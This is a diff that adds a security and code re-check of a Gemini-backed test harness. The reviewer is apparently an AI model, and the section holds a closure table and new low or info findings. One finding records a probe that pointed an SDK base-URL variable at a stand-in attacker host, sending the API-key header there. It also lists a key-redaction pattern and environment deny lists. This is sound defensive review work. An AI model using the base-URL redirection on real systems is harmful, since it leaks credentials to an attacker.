@@ -313,3 +313,115 @@ is an opt-in allowlist labelled "a reported sensitivity only" (`cli.py:137-141`,
   CSP/frame/nosniff headers, bounded streamed body, change log records `run_start` / `reset` / schedule lines
   (still plain append-only JSONL, no tamper evidence: acceptable for a local measurement log).
 * `analyze.py` is offline (no network, subprocess, eval or pickle); outputs are written inside the 0700 run folder.
+
+---
+
+# Re-check (Gemini, T-209) — combined code + security, 2026-10-07
+
+Reviewer: security-reviewer-lt (Sonnet 5.5). Tree: commit d00acf6, diff `1a4f094..d00acf6` (harness `llm.py`, `agent.py`,
+`recorder.py`, `cli.py`, `config.py`, `tools.py`, `evidence.py`, `loop.py`, `analyze.py`, tests, `pyproject.toml`, `uv.lock`), design
+`docs/live-test/DESIGN.md` section 9, fixer logs. Read-only; no model API call. Evidence gathered:
+* `uv run --group livetest pytest -q tests/test_livetest_*.py`: **358 passed** (one earlier run in this session showed 3 failures in the
+  three SDK-dependent tests; they passed on the immediate re-run and in isolation; most likely the shared `.venv` had been re-synced
+  without the `livetest` group by a concurrent `uv run`; worth knowing, not a code defect).
+* A stand-alone probe (scratchpad, not in the repo) drove the real `GeminiLLM` and the installed `google-genai` 2.26.0 over an
+  `httpx.MockTransport`: request shape, thought-signature round trip, parallel function responses, HTTP error handling, environment
+  routing. Results are quoted below.
+* `uvx pip-audit` on `uv export --frozen --all-groups` of the locked tree (195 pins): **no known vulnerabilities** (independent re-run).
+* `uv lock --check --offline`: consistent.
+
+Result: **all 16 items below CLOSED. New: 0 High, 0 Medium, 3 Low, 4 Info** (CR-LT-38..41, SEC-LT-17..19).
+
+## Closure table
+
+| Item | Status | Evidence for the Gemini provider |
+|---|---|---|
+| CR-LT-2 real client tested | **CLOSED** (real call still unproven until the smoke) | `tests/test_livetest_harness_llm.py` (21 tests): stub SDK for kwargs/blocks/`None` usage; the **real** SDK over a mocked transport (`test_the_real_sdk_sends_one_request_per_call_and_parses_the_answer`); an installed-SDK name test. My probe confirms: one POST per call to `generativelanguage.googleapis.com/v1beta/models/gemini-3.5-flash-lite:generateContent`, key only in the `x-goog-api-key` header, body `generationConfig` = `{maxOutputTokens: 16000, thinkingConfig: {thinking_level: LOW}}`, no sampling parameters. Acceptance of the verbatim MCP schemas by the API is the smoke's job (`--schema-fallback` is ready). |
+| CR-LT-3 circuit breaker | **CLOSED** | 400/401/403/404 are fatal at once (`agent.py:244-252`, `config.py` `FATAL_HTTP_STATUSES`); the status is read from `.status_code` or `.code` (`llm.http_status`; verified: `google.genai.errors.ClientError/ServerError` carry `.code`); 5 consecutive `error`/`timeout` turns stop; transient 5xx/429 only stop on a sustained streak (>=5 over >=120 s); zero model calls never `completed`. Gap: CR-LT-39 (non-error failures do not feed the breaker). |
+| CR-LT-4 max_output vs thinking | **CLOSED** (one assumption for the smoke) | `max_output_tokens` 16000 with `thinking_level` low; `MAX_TOKENS` and `MALFORMED_FUNCTION_CALL` end the turn before any tool is executed (`llm.py:373-376` clears `calls` for malformed; `agent.py` returns before `_execute` for `malformed_function_call`, `refusal`, `max_tokens`); counters and finish reasons in the summary. The design says thinking shares the 16000; the abort charge and the reserve assume it. Add to the smoke reading: no call may show `output + thinking > 16000`. |
+| CR-LT-8 cap accounting | **CLOSED** | `cost_usd` bills `(output + thinking)` at the output rate, `tool_use_prompt` at the input rate, cached at $0.03, fresh at $0.30 (`recorder.py:73-85`); the reserve uses the real maximum (`RESERVE_OUTPUT_TOKENS = MAX_OUTPUT_TOKENS`, $0.04 per call plus input at the full input price) counting calls in flight; aborted calls (cancel or `httpx.TimeoutException`, which my probe shows the SDK raises raw) are charged input estimate + 16000 x $2.50 (`agent.py:360-366`); `usage_mismatch` flags a total that does not add up. Pricing is duplicated in `analyze.PRICES` but a test pins both copies together. |
+| CR-LT-9 comparison columns | **CLOSED** | `summary.md`: total input, fresh input, cached input, cached share, output, thinking, raw tokens, fresh tokens per arm; consistency and finish-reason table; `analyze` mirrors it (raw/fresh/cached/thinking/dollars, `usage_mismatch`). |
+| SEC-LT-2 spend per response | **CLOSED** | Unchanged guards still apply to the Gemini loop: 12 tool calls per response (refused ones get an error `functionResponse` with the right name), one fetch per product per turn, fetch text cut at 80 KiB, MCP result cut at 40,000 chars, reserve-before-call; per-turn 8 rounds. |
+| SEC-LT-3 untracked spend | **CLOSED** | SDK retries are really off: 503, 429, 500, 400 and 504 each produced **exactly one** HTTP request in my probe (`HttpRetryOptions(attempts=1)`); the harness retries only 429/503 and connection errors, once, after `retry-after` or 2-5 s jitter, only if it fits the turn timeout (`agent.py:303-318`); 500/504 are not retried; timeouts are charged as billed. |
+| SEC-LT-7 redaction and env routing | **CLOSED** (guard coverage: SEC-LT-17/18) | `Redactor` pattern `AIza[0-9A-Za-z_\-]{20,}` plus exact `GEMINI_API_KEY` (also redacts a non-`AIza` key format) plus `Bearer ...` and `ab_...`; verified on an SDK error whose repr echoed an `AIza...` key (`ServerError('400 bad key [REDACTED]')`) and on an `x-goog-api-key: ...` header string. `main()` prints a redacted `repr`. `FORBIDDEN_ENV` (base URLs, Vertex/enterprise, project/location, replay modes), a differing `GOOGLE_API_KEY`, and `PROXY_ENV` are refused (`cli.py:380-431`). `GeminiLLM` builds its own `httpx.AsyncClient(trust_env=False)` and passes it as `httpx_async_client`; my probe's mock transport saw every request, so the SDK used that client (and not aiohttp, not an env proxy). |
+| SEC-LT-10 dependency | **CLOSED** (coupling: SEC-LT-19) | `google-genai>=2.25,<3`, locked 2.26.0 (30 Sep, 7 days old on 2026-10-07) with hashes; `anthropic` and its 6 transitive packages are gone; added: `google-auth`, `requests`, `urllib3`, `charset-normalizer`, `pyasn1`, `pyasn1-modules`, `tenacity`, `distro`. `pip-audit` on the whole lock re-run by me: clean. |
+| Thought-signature round trip | **CLOSED** | The model's own `Content` is appended unchanged (`llm.py:386-387`, `_contents` re-sends `raw[0]` as is). Probe: a `thoughtSignature` on the first of three parallel `functionCall` parts came back byte-for-byte on the same part in the second request; no part was dropped or reordered. |
+| Parallel function responses | **CLOSED** | All results of one response go into ONE user `Content`, one `functionResponse` part per call, in call order, with the call's name; errors are wrapped `{"error": ...}`, successes `{"result": ...}` (probe: three calls incl. two of the same function, order and names preserved, the errored one correctly wrapped). Calls beyond the 12 cap are answered with an error part so the history stays valid. |
+| `MALFORMED_FUNCTION_CALL` / `MAX_TOKENS` never executed | **CLOSED** | See CR-LT-4 row; tests `test_finish_reasons_are_normalised`, `test_a_blocked_prompt_has_no_candidate`. A prompt-blocked response (no candidates) becomes `refusal` with empty history content and ends the turn. |
+| Mutating-tool refusal (5-tool allowlist) | **CLOSED** (reporting bug: CR-LT-38) | `ALLOWED_MCP_TOOLS` = `whoami, get_queue, get_latest_status, get_status_history, publish_status`; `_dispatch` refuses every other listed tool before any MCP call, returns an error result and writes `blocked_tool_call`; `--allow-mutating-tools` re-enables (flagged in the summary); `flag_status` is now refused too. Tests `test_only_the_five_agent_tools_are_allowed`, `test_state_changing_tools_stay_listed_but_are_refused`. |
+| Usage mapping and `usage_mismatch` | **CLOSED** | `prompt_token_count` -> `prompt_tokens_total`, `cached_content_token_count` -> `cache_read` (fresh = prompt - cached, floored at 0), `candidates` -> output, `thoughts` -> thinking, `tool_use_prompt` kept apart, `cache_creation` always 0; `None`/missing fields count as 0; mismatch = reported total != sum of categories (probe: prompt 1000, cached 400, out 50, thoughts 30, total 1080 -> input 600, cache_read 400, no mismatch). |
+| Retry policy | **CLOSED** | Matches design 9.6, see SEC-LT-3 row and `tests/test_livetest_harness_recheck.py` (`only_429_and_503_are_retried_once`, `fatal_statuses_stop_the_run_without_a_retry`, `a_retry_that_does_not_fit_the_turn_timeout_is_not_made`). |
+| Key never in outputs/logs/exceptions | **CLOSED** | The key sits in the SDK client's `x-goog-api-key` header only (verified: not in the URL, not in any recorded field); all writes pass the `Redactor`; the SDK's error text can echo a key shape and is redacted before it reaches `harness.log`, the summary or stderr; `run.json` carries provider, model, thinking level, SDK version and prices but no secret. |
+
+## New findings
+
+### CR-LT-38 (Low): `blocked` is set on every failed local tool call, so "blocked tool calls" is overstated
+* `harness/tools.py` `execute` (`blocked = self._refused(name) and is_error`), `harness/tools.py` `_refused`, `analyze.py:2228`
+  (`_count_event(..., "blocked")` takes the larger of violation records and flagged tool-call rows).
+* After the move to an allowlist `_refused(name)` is true for any name outside the five, including the harness's own
+  `fetch_store_page` and `report_belief` and any unknown name. Every error from those (a store HTTP 5xx, a second fetch of
+  a product, a bad slug, a bad `report_belief` argument) is therefore written to `tool-calls.jsonl` with `"blocked": true`,
+  for the independent arm too, and `analyze` reports the larger number as "blocked tool calls". `stats.blocked_calls` and the
+  `blocked_tool_call` violation records (and the summary flag) stay correct, so only the analysis column and the raw rows mislead.
+* Scenario: the T-202 report shows non-zero blocked calls for the independent agent, which has no AgentBoard tools at all, or a
+  count that suggests the model kept trying forbidden tools.
+* Fix: set `blocked` only where `_blocked()` ran (`name in self._mcp_names and self._refused(name)`), or return a flag from
+  `_dispatch`; add a test with a failing `fetch_store_page` that expects `blocked == False`.
+
+### CR-LT-39 (Low): failures that are not `error`/`timeout` never feed the breaker
+* `harness/loop.py:190-218` (`_note_outcome`), `harness/agent.py` outcomes `malformed_function_call`, `max_tokens`, `refusal`.
+* These outcomes reset the failure streak like a success. A systematic condition (a schema the model cannot serialise,
+  repeated `MALFORMED_FUNCTION_CALL`, a prompt the API blocks, thinking eating the whole 16000) makes every agent burn calls with
+  zero beliefs until the cap; the run ends `completed` or `cost_cap`, with the evidence only in the consistency table.
+* Fix: count these three outcomes as "empty" turns and stop (`reason: errors` or a new `no_progress`) after N (for example 8)
+  consecutive empty turns across agents, or after one full round of all agents.
+
+### CR-LT-40 (Info): integral numbers from the live API are not normalised
+* `harness/llm.py:364-369` (`input=dict(call.args or {})`), `harness/tools.py` `_report` (`isinstance(price, int)`).
+* My probe shows the SDK keeps JSON integers as `int` (`price_minor` 8999 stayed `int`). If the live API ever returns an integral
+  number as `8999.0`, `report_belief` rejects it and the AgentBoard server sees a float for integer arguments. Not observed,
+  cannot be tested offline (smoke F-27 covers `anyOf`/null arguments).
+* Fix: in `_parse`, convert `float` values with `is_integer()` to `int` recursively before the call is recorded or dispatched.
+
+### CR-LT-41 (Info): the input estimate is inflated by SDK objects
+* `harness/agent.py:337` (`estimate_tokens([system, tools, messages])`), `harness/llm.py:415-418`.
+* After round 1 `messages` hold `google.genai.types.Content` objects; `json.dumps(default=str)` uses their long pydantic `repr`,
+  so the reserve is larger than the real input (conservative: earlier waits and sub-cap trips, never an overspend; the booked cost
+  uses the real usage).
+* Fix: estimate from `Content.model_dump_json(exclude_none=True)`, or leave as is and note it.
+
+### SEC-LT-17 (Low): the API base URL is not pinned, the guard is an environment blacklist
+* `harness/llm.py:239-246` (`HttpOptions` without `base_url`), `harness/cli.py:380-431`.
+* In the installed SDK `google/genai/_base_url.py` an explicit `HttpOptions.base_url` wins over `GOOGLE_GEMINI_BASE_URL` and the
+  environment is used otherwise. My probe confirmed the exposure: with `GOOGLE_GEMINI_BASE_URL=https://evil.example/` the harness's
+  client sent the request, including the `x-goog-api-key` header, to that host. The CLI refuses that variable today, but a new SDK
+  version can add another one (see SEC-LT-18) and `GeminiLLM` itself is unguarded for any other caller.
+* Fix: pass `base_url="https://generativelanguage.googleapis.com/"` in `HttpOptions` and assert it after construction; keep the
+  environment refusals as defence in depth.
+
+### SEC-LT-18 (Info): the guard test checks less than it claims
+* `tests/test_livetest_harness_llm.py:550-566` (`glob("*.py")` of the package root only), `harness/cli.py` `FORBIDDEN_ENV`.
+* `google/genai/_gaos/utils/{logger,security}.py` (the Interactions/Agents client) also read `GOOGLE_GENAI_DEBUG` (turns on
+  `logging.basicConfig(DEBUG)` and the `google.genai` logger, whose request logging would write to stderr outside the `Redactor`),
+  `GOOGLE_GENAI_API_KEY`, `GOOGLE_GENAI_ACCESS_TOKEN` and `GOOGLE_GENAI_DEFAULT_HEADERS`. They are not on the `generate_content`
+  path (verified: `google.genai._gaos` is not imported after `genai.Client(...)`), so nothing is exploitable now.
+* Fix: add the four names to `FORBIDDEN_ENV`, use `rglob("*.py")` in the test (and exclude `tests/`).
+
+### SEC-LT-19 (Info): a test-tool dependency now decides the product lock
+* `pyproject.toml` (`httpx>=0.27,<0.29` in `[project].dependencies`, `livetest = ["google-genai>=2.25,<3"]`), `uv.lock`.
+* `google-genai` requires `httpx>=0.28.1` and `websockets<17`, so the single lock moved the **product's** `httpx` 0.27.2 -> 0.28.1
+  and `websockets` (via `uvicorn[standard]`) 17.1 -> 16.1.1, for anyone installing from `uv.lock` with or without the group. The
+  fixer ran the whole project suite (3428 passed) and `pip-audit` is clean (my re-run), and the orchestrator approved the httpx bound,
+  but the `websockets` major downgrade is a second product-side change that is not mentioned in the pyproject comments or the task.
+* Fix: record both product-side moves in the gate (T-200) and in `docs/` (why the pin exists, what to revert when the live test is
+  retired), or keep the live test in its own environment (`uv run --with`/separate lock) so the product lock stays independent.
+
+## Also noted (no finding)
+* The SDK constructor builds an unused synchronous `httpx.Client` with the default `trust_env=True`; no request ever goes through it
+  (`generate_content` uses the harness's async client), and it is never closed.
+* A 500/504 may in principle have run on the server; the harness books no cost for it (design 9.6 "unverified"); the smoke's
+  cost-vs-usage check covers it.
+* Prices ($0.30 / $2.50 / $0.03) and the model id could not be verified offline; they are labelled with source and date in
+  `summary.md` and `run.json`.
+* Prompts, tool schemas and AgentBoard test data (fake accounts) go to Google; the key must belong to a paid-tier project (design 9.6),
+  otherwise the provider's data-use terms differ.
